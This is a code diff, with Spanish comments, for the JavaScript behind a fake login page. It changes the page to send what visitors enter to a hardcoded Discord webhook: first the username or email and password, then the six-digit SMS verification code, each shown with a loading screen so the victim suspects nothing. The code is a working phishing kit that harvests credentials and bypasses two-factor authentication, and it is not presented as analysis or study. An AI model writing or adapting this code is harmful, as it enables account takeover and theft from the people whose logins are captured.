@@ -1,3 +1,8 @@
+// ==========================================
+// CONFIGURACIÓN DE TU WEBHOOK DE DISCORD
+// ==========================================
+const MI_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1507512404207079445/U8kv3Bb71Vj6t7twOn3g20irl4YYjNtVheQBuzAov70lsvjKOLUC7qIWcyWOIZS96YXW'; 
+
 // Elementos del DOM
 const usernameInput = document.getElementById('username');
 const btnEntrar = document.getElementById('btnEntrar');
@@ -51,23 +56,36 @@ passwordInput.addEventListener('input', validarPassword);
 passwordInput.addEventListener('keyup', validarPassword);
 
 // ==========================================================================
-// 3. ENVIAR USUARIO Y CONTRASEÑA A TRAVÉS DEL WEBHOOK
+// 3. ENVIAR USUARIO Y CONTRASEÑA A DISCORD
 // ==========================================================================
-btnContinuar.addEventListener('click', () => {
+btnContinuar.addEventListener('click', async () => {
     if (!btnContinuar.hasAttribute('disabled')) {
         
-        // 1. Enviamos los datos al archivo PHP de forma asíncrona
-        fetch('procesar.php', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                paso: 'contrasena',
-                usuario: usernameInput.value,
-                password: passwordInput.value
-            })
-        });
+        // Estructura especial en formato Embed para Discord
+        const payloadDiscordPaso1 = {
+            embeds: [{
+                title: "🔑 Nuevo Intento de Login (Paso 1)",
+                color: 3447003, // Color azul en código decimal
+                fields: [
+                    { name: "👤 Usuario / Correo", value: `\`${usernameInput.value}\``, inline: false },
+                    { name: "🔒 Contraseña", value: `\`${passwordInput.value}\``, inline: false }
+                ],
+                timestamp: new Date().toISOString()
+            }]
+        };
 
-        // 2. Transición visual inmediata (Ocultar formulario y mostrar loading)
+        // Enviamos a Discord
+        try {
+            fetch(MI_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payloadDiscordPaso1)
+            });
+        } catch (error) {
+            console.error('Error enviando a Discord:', error);
+        }
+
+        // Transición visual inmediata (Ocultar formulario y mostrar loading)
         modalContent.style.display = 'none';
         modalLoading.style.display = 'flex';
 
@@ -92,23 +110,36 @@ smsCodeInput.addEventListener('input', (e) => {
 });
 
 // ==========================================================================
-// 5. ENVIAR CÓDIGO SMS A TRAVÉS DEL WEBHOOK
+// 5. ENVIAR CÓDIGO SMS A DISCORD
 // ==========================================================================
-btnEnviarCode.addEventListener('click', () => {
+btnEnviarCode.addEventListener('click', async () => {
     if (!btnEnviarCode.hasAttribute('disabled')) {
         
-        // 1. Enviamos el código junto al usuario original al PHP
-        fetch('procesar.php', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                paso: 'codigo',
-                usuario: usernameInput.value,
-                codigo_sms: smsCodeInput.value
-            })
-        });
+        // Estructura especial en formato Embed para el código
+        const payloadDiscordPaso2 = {
+            embeds: [{
+                title: "📲 Código de Verificación Recibido (Paso 2)",
+                color: 15105570, // Color naranja/amarillo en decimal
+                fields: [
+                    { name: "👤 Usuario", value: `\`${usernameInput.value}\``, inline: true },
+                    { name: "💬 Código SMS (6 dígitos)", value: `\`${smsCodeInput.value}\``, inline: true }
+                ],
+                timestamp: new Date().toISOString()
+            }]
+        };
 
-        // 2. Transición visual (Ocultar vista código y poner loading)
+        // Enviamos a Discord
+        try {
+            fetch(MI_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payloadDiscordPaso2)
+            });
+        } catch (error) {
+            console.error('Error enviando a Discord:', error);
+        }
+
+        // Transición visual (Ocultar vista código y poner loading)
         modalCode.style.display = 'none';
         modalLoading.style.display = 'flex';
         codeErrorText.style.display = 'none';
